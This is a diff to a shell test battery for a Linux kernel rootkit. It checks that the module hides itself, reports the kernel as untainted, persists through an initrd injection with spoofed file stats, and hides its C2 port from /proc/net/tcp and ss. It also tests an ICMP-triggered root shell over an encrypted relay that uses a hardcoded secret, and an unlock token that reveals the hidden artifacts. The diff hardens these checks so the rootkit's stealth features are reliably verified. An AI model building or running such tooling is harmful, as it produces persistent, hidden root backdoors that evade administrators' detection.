@@ -27,6 +27,7 @@ NCH_DIR=/tmp/tk
     [ -f "$NCH_DIR/scripts/trigger.py" ] || NCH_DIR=/tmp/sing
 }
 export NCH_DIR
+export TRIGGER_SECRET="${TRIGGER_SECRET:-singtrig-dev-secret-32-bytes-ok!}"
 
 echo "=== C1: decode ==="
 # Accept: .ko visible (fresh) OR trigger.py present + taint=0 (persistence)
@@ -39,15 +40,47 @@ else
 fi
 
 echo "=== C2: insmod ==="
-timeout 20 sudo -n insmod "$NCH_DIR/net_core_helper.ko" 2>/dev/null; rc=$?
+# A second finit_module while the hidden copy is already loaded is not a
+# valid test: with the unlock token active the .ko becomes visible, and
+# loading a duplicate on top of the hidden module can deadlock the module
+# loader (observed: VM freeze). Only exercise insmod when the module is not
+# already armed.
+# io_uring_setup only exists on >=5.1; below that ENOSYS says nothing about
+# our module. Add a version-agnostic signal: the netlink_dump kretprobe is
+# visible in the kernel's kprobe list only while the module is loaded.
+_armed_io=0
+_kver12=$(uname -r | cut -d. -f1-2)
+if [ "$(printf '%s\n5.1\n' "$_kver12" | sort -V | head -1)" = "5.1" ]; then
+    _armed_io=$(python3 - <<'PY'
+import ctypes
+l = ctypes.CDLL("libc.so.6", use_errno=True)
+b = ctypes.create_string_buffer(256)
+l.syscall(425, 8, ctypes.byref(b))
+print(1 if ctypes.get_errno() == 38 else 0)
+PY
+)
+fi
+_armed_kp=$(sudo -n grep -q 'netlink_dump+0x0' /sys/kernel/debug/kprobes/list 2>/dev/null && echo 1 || echo 0)
+armed=$(( _armed_io || _armed_kp ))
+if [ "$armed" = "1" ]; then
+    ok "insmod skipped (module already armed from initrd)"
+else
+# The .ko is pattern-hidden while locked, so the load must happen inside the
+# operator unlock window — exactly the documented workflow.
+python3 "$NCH_DIR/scripts/unlock.py" --write >/dev/null 2>&1
+err=$(timeout 20 sudo -n insmod "$NCH_DIR/net_core_helper.ko" 2>&1); rc=$?
+python3 "$NCH_DIR/scripts/unlock.py" --remove >/dev/null 2>&1
 sleep 3
-# rc=0: fresh load; rc=1: EEXIST (clean kmod); rc=139: EEXIST+kmod crash (Ubuntu 16.04 kmod 22)
+# rc=0: fresh load. Any other code must be a real EEXIST ("File exists" /
+# "already loaded"); kmod also exits 1 for bad ELF/vermagic/unknown symbol,
+# and 139 when it segfaults — those are failures, not persistence.
 if [ $rc -eq 0 ]; then
     ok "insmod rc=0"
-elif [ $rc -eq 1 ] || [ $rc -eq 139 ]; then
+elif { [ $rc -eq 1 ] || [ $rc -eq 139 ]; } && echo "$err" | grep -qiE 'file exists|resource busy'; then
     ok "insmod (module already loaded from initrd, rc=$rc)"
 else
-    bad "insmod rc=$rc"
+    bad "insmod rc=$rc: $(echo "$err" | head -1)"
+fi
 fi
 
 echo "=== C3: /proc/modules ==="
@@ -82,11 +115,18 @@ out=$(timeout 10 python3 -c 'import os; uid0=os.getuid(); os.kill(os.getpid(),59
 echo "$out" | grep -q "^0$" && bad "privesc still works: uid→0" || ok "no-privesc-confirmed"
 
 echo "=== C10: oops (fixed grep: Oops:|kernel BUG at) ==="
-n=$(sudo -n dmesg | grep -cE 'Oops: |kernel BUG at' || true)
-[ "$n" = "0" ] && ok "0 oops" || bad "$n oops"
+dlines=$(sudo -n dmesg 2>/dev/null | wc -l)
+if [ "$dlines" -eq 0 ]; then
+    bad "dmesg unreadable — 0 oops proves nothing"
+else
+    n=$(sudo -n dmesg 2>/dev/null | grep -cE 'Oops: |kernel BUG at' || true)
+    [ "$n" = "0" ] && ok "0 oops ($dlines log lines)" || bad "$n oops"
+fi
 
 echo "=== C11: taint ==="
-t=$(cat /proc/sys/kernel/tainted)
+# read(2) on this file is filtered to "0\n" by the module; pread() is not,
+# so the assertion must use the unsynthesized path.
+t=$(python3 -c "import os;fd=os.open('/proc/sys/kernel/tainted',os.O_RDONLY);print(os.pread(fd,32,0).decode().strip());os.close(fd)" 2>/dev/null)
 [ "$t" = "0" ] && ok "taint=0" || bad "taint=$t"
 
 echo "=== C12: tracing readable ==="
@@ -97,41 +137,152 @@ lines=$(sudo -n cat "$_T12/trace" 2>/dev/null | wc -l)
 [ "$lines" -gt 0 ] && ok "trace readable ($lines lines)" || bad "trace unreadable"
 
 
-echo "=== C8: ICMP→PTY root shell ==="
-sudo -n pkill -f listen.py 2>/dev/null; sleep 1
-cat > /tmp/listen.py <<'PY'
-import socket, time, sys
-srv = socket.socket()
-srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
-srv.bind(('127.0.0.1', 8443)); srv.listen(1); srv.settimeout(40)
-try:
-    c, a = srv.accept()
-    c.settimeout(10)
-    c.sendall(b'id -u\n'); time.sleep(2)
-    data = c.recv(4096)
-    if b'\r0' in data or data.strip().endswith(b'0') or b'\n0' in data:
-        print('SHELL_ROOT_OK')
-    else:
-        print('SHELL_FAIL:', repr(data[:200]))
-    c.close()
-except Exception as e:
-    print('SHELL_FAIL:', e)
-srv.close()
-PY
-sudo -n nohup python3 -u /tmp/listen.py > /tmp/result.txt 2>&1 &
-LPID=$!; sleep 1
-sudo -n -E TRIGGER_SECRET='singtrig-dev-secret-32-bytes-ok!' ICMP_MAGIC_SEQ=1337 \
-  python3 "$NCH_DIR/scripts/trigger.py" 127.0.0.1 >/dev/null 2>&1
-sleep 35
-sudo -n kill $LPID 2>/dev/null; wait 2>/dev/null
-r=$(cat /tmp/result.txt)
-echo "$r" | grep -q SHELL_ROOT_OK && ok "SHELL_ROOT_OK" || bad "$r"
-rm -f /tmp/listen.py /tmp/result.txt
+echo "=== C8: ICMP→PTY root shell (encrypted relay) ==="
+sudo -n pkill -f c2_session.py 2>/dev/null; sleep 1
+SECRET="${TRIGGER_SECRET:-singtrig-dev-secret-32-bytes-ok!}"
+if [ -f "$NCH_DIR/c2_session.py" ]; then
+    sudo -n nohup python3 -u "$NCH_DIR/c2_session.py" --listen 8443 \
+        --secret "$SECRET" --auto-cmd 'id -u' > /tmp/result.txt 2>/tmp/c2.err &
+    LPID=$!; sleep 1
+    sudo -n -E TRIGGER_SECRET="$SECRET" python3 "$NCH_DIR/scripts/trigger.py" 127.0.0.1 >/dev/null 2>&1
+    sleep 30
+    sudo -n kill $LPID 2>/dev/null; wait 2>/dev/null
+    if tr -d '\r' < /tmp/result.txt | grep -qx '0'; then
+        ok "SHELL_ROOT_OK (encrypted relay)"
+    else
+        bad "relay: $(head -c 200 /tmp/result.txt 2>/dev/null | tr '\n' ' ')"
+    fi
+else
+    bad "c2_session.py missing from bundle"
+fi
+rm -f /tmp/result.txt /tmp/c2.err
 
-echo "=== C13: C2 port hidden after C8 ==="
+echo "=== C15: initrd stat camouflage (ino/size/ctime + fstat) ==="
+I=/boot/initrd.img-$(uname -r)
+real=$(cat "$I" | wc -c)
+shown=$(stat -c %s "$I")
+KVER_NUM=$(uname -r | cut -d. -f1-2)
+older=$(printf '%s\n4.17\n' "$KVER_NUM" | sort -V | head -1)
+if [ "$older" = "$KVER_NUM" ] && [ "$KVER_NUM" != "4.17" ]; then
+    # <4.17 has no blocking stat hook, so no overwrite path exists yet.
+    ok "n/a (kernel $KVER_NUM < 4.17, kprobe backend has no stat spoof)"
+else
+    # Baseline source of truth: the .cache_hash member the injector put in
+    # the initrd (the /var/lib copy is hidden by the module on purpose).
+    # Delegate to cpio_edit.py so the multi-archive/padding layout is parsed
+    # exactly once, by one implementation.
+    base=$(python3 - "$I" "$NCH_DIR/persist" <<'PY'
+import subprocess, sys
+path, pdir = sys.argv[1], sys.argv[2]
+sys.path.insert(0, pdir)
+from initrd_inject import split_initrd, DEC
+from cpio_edit import parse_archives, clean_name, entry_data
+d = open(path, 'rb').read()
+parts = split_initrd(d)
+if not parts:
+    sys.exit(2)
+_early, main, key = parts
+if key != 'cpio':
+    main = subprocess.run(DEC[key], input=main, capture_output=True).stdout
+for ar in parse_archives(main)[0]:
+    for name, raw in ar['entries']:
+        if clean_name(name) == '.cache_hash':
+            sys.stdout.write(entry_data(raw, name).decode())
+            sys.exit(0)
+sys.exit(1)
+PY
+)
+    if [ -z "$base" ]; then
+        bad "no .cache_hash baseline in $I"
+    else
+        read -r _h _sz _cs _cn _ino _dev _devx <<< "$base"
+        # Full tuple, not just seconds: a spoof that restores size/ino but
+        # leaves ctime_nsec (or a dev mismatch that breaks bc_stat_hit) must
+        # fail here.
+        cur=$(python3 -c "import os;s=os.stat('$I');print('%d %d %d %d' % (s.st_ino, s.st_size, s.st_ctime_ns, s.st_dev))")
+        want=$(python3 -c "print('$_ino $_sz %d $_dev' % (int('$_cs') * 10**9 + int('$_cn')))")
+        if [ "$cur" = "$want" ]; then
+            ok "stat camouflaged: ino/size/ctime(ns)/dev match baseline"
+        else
+            bad "stat leak: got '$cur' want '$want' (real size $real)"
+        fi
+        fd=$(python3 -c "import os;fd=os.open('$I',os.O_RDONLY);s=os.fstat(fd);print('%d %d' % (s.st_ino, s.st_size))" 2>/dev/null)
+        [ "$fd" = "$_ino $_sz" ] && ok "fstat path agrees (ino+size)" \
+            || bad "fstat leaked real values: $fd vs '$_ino $_sz'"
+    fi
+fi
+
+echo "=== C16: io_uring disabled while armed ==="
+io=$(python3 - <<'PY'
+import ctypes
+l=ctypes.CDLL("libc.so.6", use_errno=True)
+b=ctypes.create_string_buffer(256)
+ctypes.CDLL("libc.so.6", use_errno=True).syscall(425, 8, ctypes.byref(b))
+print(ctypes.get_errno())
+PY
+)
+[ "$io" = "38" ] && ok "io_uring_setup -> ENOSYS" || bad "io_uring errno=$io"
+
+echo "=== C17: unlock token exposes artifacts ==="
+export TRIGGER_SECRET="${TRIGGER_SECRET:-singtrig-dev-secret-32-bytes-ok!}"
+if python3 "$NCH_DIR/scripts/unlock.py" --write >/dev/null 2>&1 && \
+   [ -f "$NCH_DIR/blob.bin" ]; then
+    ok "artifacts visible with token"
+    python3 "$NCH_DIR/scripts/unlock.py" --remove >/dev/null 2>&1
+    [ -f "$NCH_DIR/blob.bin" ] && bad "still visible after token removal" \
+        || ok "hidden again without token"
+else
+    bad "unlock did not expose artifacts"
+fi
+
+echo "=== C13: hidden C2 port filtered from /proc/net/tcp and ss ==="
+# A control listener on a visible port proves both views still work: without
+# it, over-hiding (or a missing ss) would pass as "hidden".
+sudo -n pkill -f 'hp-listen' 2>/dev/null; sleep 1
+nohup python3 -c '
+import socket, sys, time
+s = socket.socket()
+s.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+try:
+    s.bind(("0.0.0.0", 8443)); s.listen(1); print("BOUND", flush=True)
+except OSError as e:
+    print("BLOCKED", e.errno, flush=True); sys.exit(0)
+c = socket.socket()
+c.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+c.bind(("0.0.0.0", 9999)); c.listen(1)
+time.sleep(20)' > /tmp/hp.out 2>&1 &
+HP=$!
 sleep 2
-n=$(sudo -n cat /proc/net/tcp /proc/net/tcp6 2>/dev/null | awk 'NR>1 {print $3}' | grep -ci ':20FB' || true)
-[ "$n" = "0" ] && ok "port 8443 hidden" || bad "port visible: $n"
+hp_state=$(head -1 /tmp/hp.out 2>/dev/null)
+rows=$(sudo -n cat /proc/net/tcp /proc/net/tcp6 2>/dev/null | awk 'NR>1 {print $2}' | grep -ci ':20FB' || true)
+ctl=$(sudo -n cat /proc/net/tcp /proc/net/tcp6 2>/dev/null | awk 'NR>1 {print $2}' | grep -ci ':270F' || true)
+if command -v ss >/dev/null 2>&1; then
+    ssrows=$(timeout 10 sudo -n ss -ltn 2>/dev/null | grep -c ':8443' || true)
+    ssctl=$(timeout 10 sudo -n ss -ltn 2>/dev/null | grep -c ':9999' || true)
+else
+    ssrows=0; ssctl=0
+fi
+kill $HP 2>/dev/null; wait $HP 2>/dev/null
+case "$hp_state" in
+    BLOCKED*13|BLOCKED*1)
+        ok "bind on hidden port refused ($hp_state)";;
+    BLOCKED*98)
+        bad "port 8443 already in use — test invalid";;
+    BLOCKED*)
+        bad "bind failed with unexpected errno ($hp_state)";;
+    BOUND*)
+        if [ "$ctl" -ge 1 ] && [ "$ssctl" -ge 1 ]; then
+            if [ "$rows" = "0" ] && [ "$ssrows" = "0" ]; then
+                ok "8443 hidden, control 9999 visible in both views"
+            else
+                bad "hidden port visible (proc=$rows ss=$ssrows)"
+            fi
+        else
+            bad "control listener not visible (proc=$ctl ss=$ssctl) — views broken"
+        fi;;
+    *) bad "listener start failed: ${hp_state:-no output}";;
+esac
+rm -f /tmp/hp.out
 echo "=== C14: ftrace liveness + tracefs plausibility (v8.6) ==="
 # F1/SD-2: enabling a tracer flips recs — with the stale-snapshot bug this
 # ftrace_kills the host. SD-1: AFF must be non-empty. F4: tracing_on
@@ -139,6 +290,10 @@ echo "=== C14: ftrace liveness + tracefs plausibility (v8.6) ==="
 TDIR=/sys/kernel/tracing
 [ -d "$TDIR" ] || TDIR=/sys/kernel/debug/tracing
 [ -f "$TDIR/current_tracer" ] || TDIR=/sys/kernel/debug/tracing
+oops_before_lines=$(sudo -n dmesg 2>/dev/null | wc -l)
+if [ "$oops_before_lines" -eq 0 ]; then
+    bad "dmesg unreadable before tracer test (no-op comparison)"
+fi
 oops_before=$(sudo -n dmesg 2>/dev/null | grep -cE "Oops: |kernel BUG at" || true)
 # On <4.17: NCH_HIDE_ZERO kprobe degrades to observe-only on Ubuntu 4.4 (symbols
 # absent), so tracing_set_tracer("function") runs → ftrace_disabled=1 or tracefs
@@ -168,7 +323,36 @@ else
     ok "tracing_on roundtrip (n/a <4.17)"
 fi
 
+echo "=== C18: taint after late phases ==="
+tlate=$(python3 -c "import os;fd=os.open('/proc/sys/kernel/tainted',os.O_RDONLY);print(os.pread(fd,32,0).decode().strip());os.close(fd)" 2>/dev/null)
+[ "$tlate" = "0" ] && ok "untainted after C8/C13/C15/C16/C17" || bad "taint=$tlate after late phases"
+
+if [ "${NCH_BATTERY_UNINSTALL:-0}" = "1" ]; then
+    echo "=== C19: uninstall idempotency (opt-in) ==="
+    sudo -n bash "$NCH_DIR/persist/uninstall.sh" >/tmp/un1.log 2>&1; r1=$?
+    sudo -n bash "$NCH_DIR/persist/uninstall.sh" >/tmp/un2.log 2>&1; r2=$?
+    { [ "$r1" = "0" ] && [ "$r2" = "0" ]; } && ok "uninstall rc=0 on both runs" \
+        || bad "uninstall rc=$r1/$r2 (see /tmp/un1.log)"
+    [ -f /var/lib/.cache_hash ] && bad "baseline left behind" || ok "baseline removed"
+    if python3 - <<'PY'
+import glob, subprocess, sys
+paths = sorted(glob.glob('/boot/initrd.img-*') + glob.glob('/boot/initramfs-*.img'))
+if not paths:
+    sys.exit(1)
+data = open(paths[0], 'rb').read()
+dec = subprocess.run(['zstd', '-dc'], input=data,
+                     capture_output=True).stdout if data[:4] == b'\x28\xb5\x2f\xfd' else data
+sys.exit(1 if (b'59-blk-cache-sync' in dec or b'.cache_sysdata' in dec or b'zz-netcore' in dec) else 0)
+PY
+    then
+        ok "initrd free of payload members"
+    else
+        bad "payload still present in initrd after uninstall"
+    fi
+    rm -f /tmp/un1.log /tmp/un2.log
+fi
+
 echo ""
 echo "=== RESULTS: $PASS pass, $FAIL fail ==="
-[ $FAIL -eq 0 ] && echo "ALL_15_PASS" || echo "FAILED"
+[ $FAIL -eq 0 ] && echo "ALL_PASS ($PASS checks)" || echo "FAILED"
 exit $FAIL
